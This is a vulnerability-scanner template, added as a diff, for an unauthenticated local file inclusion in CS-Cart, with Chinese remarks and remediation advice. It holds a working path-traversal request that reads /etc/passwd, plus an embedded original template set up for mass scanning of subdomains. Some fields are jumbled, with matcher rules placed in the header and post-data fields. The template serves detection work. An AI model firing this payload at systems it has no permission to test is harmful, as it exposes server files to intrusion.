@@ -1,0 +1,81 @@
+Id:
+VulnIde: 'vuln-Tss-0912-2'
+Name: 'CS-Cart未经验证的LFIcs-cart-unauthenticated-lfi-1283_CS-Cart未经验证的LFIcs-cart-unauthenticated-lfi-1283_cs-cart-unauthenticated-lfi_CS-Cart unauthenticated LFI'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/classes/phpmailer/class.cs_phpmailer.php?classes_dir=../../../../../../../../../../../etc/passwd%00'
+    Headers: |-
+      matchers-condition: and
+      matchers: 
+    PostData: |-
+      - type: regex
+      regex:
+      - "root:.*:0:0:"
+      - type: status
+      status:
+      - 200
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: 'root:x:0:0'
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CS-Cart未经验证的LFIcs-cart-unauthenticated-lfi-1283_CS-Cart未经验证的LFIcs-cart-unauthenticated-lfi-1283_cs-cart-unauthenticated-lfi_CS-Cart unauthenticated LFI
+
+
+
+
+
+  id: cs-cart-unauthenticated-lfi
+  info:
+  name: CS-Cart unauthenticated LFI
+  author: 0x_Akoko
+  severity: high
+  reference: https://cxsecurity.com/issue/WLB-2020100100
+  tags: cscart,lfi
+  requests:
+  - payloads:
+  Subdomains: /home/mahmoud/Wordlist/AllSubdomains.txt
+  attack: sniper
+  threads: 100
+  raw:
+  - |
+  GET /classes/phpmailer/class.cs_phpmailer.php?classes_dir=../../../../../../../../../../../etc/passwd%00 HTTP/1.1
+  Host: {{Subdomains}}
+  matchers-condition: and
+  matchers:
+  - type: regex
+  regex:
+  - "root:.*:0:0:"
+  - type: status
+  status:
+  - 200
+
+
+
+
+  cs-cart-unauthenticated-lfi-1283.yaml
+  【判定依据】响应体出现 `root:x:0:0`（Linux /etc/passwd 首行）——文件内容被读出来了，是硬证据。
+  【已知边界】只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+  【语料来源】xsssql（xsssql/aid-21540）
+Solution: |-
+  对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://cxsecurity.com/issue/WLB-2020100100'
+PocType: yaml
+PocNum: 1
+Hash: ""
